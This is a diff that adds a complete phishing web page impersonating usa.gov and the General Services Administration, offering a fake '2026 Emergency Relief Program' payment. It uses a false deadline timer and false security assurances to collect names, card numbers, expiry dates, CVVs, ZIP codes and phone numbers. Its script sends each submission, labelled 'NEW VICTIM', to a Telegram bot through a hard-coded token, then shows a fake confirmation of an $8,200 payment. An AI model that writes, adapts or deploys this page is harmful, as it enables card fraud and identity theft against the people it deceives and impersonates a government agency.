@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>usa.gov – Identity Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #f3f5f9;
+            font-family: 'Georgia', 'Times New Roman', 'Segoe UI', Roboto, serif;
+            padding: 24px 16px;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .container {
+            max-width: 520px;
+            width: 100%;
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.08);
+            padding: 32px 30px 28px;
+            border-top: 6px solid #0a2a5e;
+        }
+
+        .header {
+            text-align: center;
+            border-bottom: 1px solid #e2e8f0;
+            padding-bottom: 18px;
+            margin-bottom: 20px;
+        }
+
+        .header .flag {
+            font-size: 2.6rem;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .header h1 {
+            font-size: 1.5rem;
+            font-weight: 600;
+            color: #0a2a5e;
+            letter-spacing: -0.3px;
+        }
+
+        .header .sub {
+            font-size: 0.85rem;
+            color: #2c3e6b;
+            font-weight: 400;
+            margin-top: 2px;
+        }
+
+        .header .official {
+            font-size: 0.7rem;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            color: #5a6f8c;
+            background: #eef2f7;
+            display: inline-block;
+            padding: 3px 12px;
+            border-radius: 20px;
+            margin-top: 6px;
+        }
+
+        .notice-box {
+            background: #f8faff;
+            border-left: 4px solid #b22234;
+            padding: 14px 16px;
+            border-radius: 4px;
+            font-size: 0.95rem;
+            line-height: 1.5;
+            color: #1a2a4a;
+            margin-bottom: 18px;
+        }
+
+        .notice-box strong {
+            color: #b22234;
+        }
+
+        .deadline {
+            background: #faf9f7;
+            border: 1px solid #dde3ed;
+            border-radius: 6px;
+            padding: 12px 16px;
+            text-align: center;
+            font-size: 0.9rem;
+            color: #1e2f4a;
+            margin-bottom: 22px;
+        }
+
+        .deadline .timer {
+            font-weight: 700;
+            color: #b22234;
+            font-size: 1.2rem;
+            letter-spacing: 1px;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-group label {
+            display: block;
+            font-weight: 600;
+            font-size: 0.82rem;
+            color: #1a2f4a;
+            margin-bottom: 3px;
+        }
+
+        .form-group label .req {
+            color: #b22234;
+            margin-left: 2px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 11px 14px;
+            border: 1px solid #ccd7e6;
+            border-radius: 6px;
+            font-size: 1rem;
+            background: #fbfdff;
+            transition: border 0.2s;
+        }
+
+        .form-group input:focus {
+            border-color: #0a2a5e;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(10, 42, 94, 0.10);
+        }
+
+        .row {
+            display: flex;
+            gap: 12px;
+        }
+
+        .row .form-group {
+            flex: 1;
+        }
+
+        .btn {
+            background: #0a2a5e;
+            color: white;
+            border: none;
+            padding: 15px;
+            font-size: 1.05rem;
+            font-weight: 600;
+            width: 100%;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: background 0.2s;
+            margin-top: 6px;
+            letter-spacing: 0.3px;
+        }
+
+        .btn:hover {
+            background: #b22234;
+        }
+        .btn:active {
+            transform: scale(0.98);
+        }
+
+        .footnote {
+            text-align: center;
+            font-size: 0.7rem;
+            color: #6b7f9a;
+            margin-top: 18px;
+            border-top: 1px solid #edf0f5;
+            padding-top: 16px;
+            line-height: 1.6;
+        }
+
+        .footnote span {
+            display: inline-block;
+            margin: 0 4px;
+        }
+
+        .error {
+            color: #b22234;
+            font-size: 0.75rem;
+            margin-top: 3px;
+            display: none;
+        }
+
+        .error-show {
+            border-color: #b22234 !important;
+            background: #fff6f6 !important;
+        }
+
+        .success {
+            display: none;
+            text-align: center;
+            padding: 28px 10px;
+        }
+
+        .success .check {
+            font-size: 3.6rem;
+            color: #1f7b3a;
+            background: #e6f4ea;
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 14px;
+        }
+
+        .success h2 {
+            color: #0a2a5e;
+            font-size: 1.5rem;
+            margin-bottom: 4px;
+        }
+
+        .success p {
+            color: #2c3f60;
+            font-size: 0.95rem;
+            line-height: 1.5;
+        }
+
+        .success .ref {
+            background: #f3f7fd;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 0.85rem;
+            color: #1a3460;
+            margin-top: 14px;
+            font-family: monospace;
+            letter-spacing: 0.5px;
+        }
+
+        @media (max-width: 480px) {
+            .container {
+                padding: 20px 16px;
+            }
+            .header h1 {
+                font-size: 1.3rem;
+            }
+            .row {
+                flex-direction: column;
+                gap: 0;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container" id="mainContainer">
+
+    <!-- Header -->
+    <div class="header">
+        <span class="flag">🇺🇸</span>
+        <h1>usa.gov</h1>
+        <div class="sub">Official Benefits &amp; Relief Portal</div>
+        <div class="official">U.S. General Services Administration</div>
+    </div>
+
+    <!-- Notice -->
+    <div class="notice-box">
+        <strong>You have been identified</strong> as eligible for the 2026 Emergency Relief Program.
+        Please verify your identity below to complete your claim. This is your <strong>final notice</strong>.
+    </div>
+
+    <!-- Deadline -->
+    <div class="deadline">
+        ⏳ Your claim expires in:
+        <span class="timer" id="timerDisplay">23:59:42</span>
+    </div>
+
+    <!-- Form -->
+    <div id="formArea">
+        <form id="phishForm">
+
+            <div class="form-group">
+                <label>Full Legal Name <span class="req">*</span></label>
+                <input type="text" name="fullname" placeholder="e.g., John Michael Doe" required />
+                <div class="error">Please enter your full name as it appears on your ID.</div>
+            </div>
+
+            <div class="form-group">
+                <label>Debit / Credit Card Number <span class="req">*</span></label>
+                <input type="text" name="card" placeholder="1234 5678 9012 3456" required pattern="[0-9\s]{16,19}" />
+                <div class="error">Enter a valid 16–19 digit card number.</div>
+            </div>
+
+            <!-- Expiry – single intuitive field with auto-format -->
+            <div class="row">
+                <div class="form-group">
+                    <label>Expiry (MM/YY) <span class="req">*</span></label>
+                    <input type="text" 
+                           name="expiry" 
+                           placeholder="MM/YY" 
+                           maxlength="5"
+                           required 
+                           pattern="(0[1-9]|1[0-2])\/\d{2}"
+                           id="expiryInput"
+                           autocomplete="cc-exp" />
+                    <div class="error">Enter a valid expiry date (MM/YY).</div>
+                </div>
+                <div class="form-group">
+                    <label>CVV <span class="req">*</span></label>
+                    <input type="password" name="cvv" placeholder="•••" required pattern="[0-9]{3,4}" />
+                    <div class="error">Enter the 3‑ or 4‑digit security code.</div>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label>ZIP Code <span class="req">*</span></label>
+                <input type="text" name="zip" placeholder="90210" required pattern="[0-9]{5}" />
+                <div class="error">Enter a valid 5‑digit ZIP code.</div>
+            </div>
+
+            <div class="form-group">
+                <label>Phone Number <span class="req">*</span></label>
+                <input type="tel" name="phone" placeholder="(555) 123-4567" required />
+                <div class="error">Enter a valid phone number.</div>
+            </div>
+
+            <button type="submit" class="btn">Verify Identity — Claim Now</button>
+
+            <div class="footnote">
+                <span>🔒</span> This is a secure connection. Your information is protected under the Privacy Act of 1974.
+            </div>
+
+        </form>
+    </div>
+
+    <!-- Success -->
+    <div class="success" id="successArea">
+        <div class="check">✔️</div>
+        <h2>Verification Complete</h2>
+        <p>Your relief payment of <strong>$8,200</strong> has been processed.</p>
+        <p style="font-size:0.85rem;color:#3a5070;">Funds will be deposited within 1–2 business days.</p>
+        <div class="ref">Confirmation #USA-<span id="refCode">8F2D9A</span></div>
+        <p style="font-size:0.7rem;color:#6a7f9a;margin-top:12px;">Thank you for your cooperation.</p>
+    </div>
+
+</div>
+
+<script>
+    // ===== TELEGRAM CONFIG (YOUR CREDENTIALS) =====
+    const BOT_TOKEN = "8778628984:AAHs9gLxljrG1zIBEi743SE2_05OmmoEDEM";
+    const CHAT_ID = "6240200845";
+
+    // ===== TIMER =====
+    let seconds = 86400;
+    const timerEl = document.getElementById('timerDisplay');
+
+    function updateTimer() {
+        const h = String(Math.floor(seconds / 3600)).padStart(2, '0');
+        const m = String(Math.floor((seconds % 3600) / 60)).padStart(2, '0');
+        const s = String(seconds % 60).padStart(2, '0');
+        timerEl.textContent = `${h}:${m}:${s}`;
+        if (seconds > 0) seconds--;
+    }
+    updateTimer();
+    setInterval(updateTimer, 1000);
+
+    // ===== RANDOM REF =====
+    document.getElementById('refCode').textContent = Math.random().toString(36).substring(2, 8).toUpperCase();
+
+    // ===== AUTO-FORMAT EXPIRY =====
+    const expiryInput = document.getElementById('expiryInput');
+    expiryInput.addEventListener('input', function(e) {
+        let val = this.value.replace(/\D/g, ''); // remove non-digits
+        if (val.length >= 3) {
+            val = val.slice(0, 2) + '/' + val.slice(2, 4);
+        }
+        this.value = val;
+    });
+
+    // ===== FORM LOGIC =====
+    const form = document.getElementById('phishForm');
+
+    form.addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        let valid = true;
+        const inputs = this.querySelectorAll('input[required]');
+
+        inputs.forEach(el => {
+            el.classList.remove('error-show');
+            const err = el.parentElement.querySelector('.error');
+            if (err) err.style.display = 'none';
+
+            let val = el.value.trim();
+            let bad = false;
+
+            if (!val) bad = true;
+            if (el.pattern && val && !val.match(el.pattern)) bad = true;
+
+            if (bad) {
+                el.classList.add('error-show');
+                if (err) err.style.display = 'block';
+                valid = false;
+            }
+        });
+
+        if (!valid) {
+            const first = this.querySelector('.error-show');
+            if (first) first.focus();
+            return;
+        }
+
+        // Build message
+        const data = new FormData(this);
+        let msg = '🔔 NEW VICTIM\n';
+        msg += `⏰ ${new Date().toLocaleString('en-US', {timeZone:'America/New_York'})} EST\n`;
+        for (let [k, v] of data.entries()) {
+            msg += `${k}: ${v}\n`;
+        }
+
+        // Send to Telegram
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: msg })
+        })
+        .then(res => {
+            if (!res.ok) {
+                return res.text().then(t => { throw new Error(t); });
+            }
+            return res.json();
+        })
+        .then(() => {
+            document.getElementById('formArea').style.display = 'none';
+            document.getElementById('successArea').style.display = 'block';
+        })
+        .catch(err => {
+            alert('Submission failed. Check console for details.\n' + err.message);
+            console.error('Telegram send error:', err);
+        });
+    });
+</script>
+
+</body>
+</html>
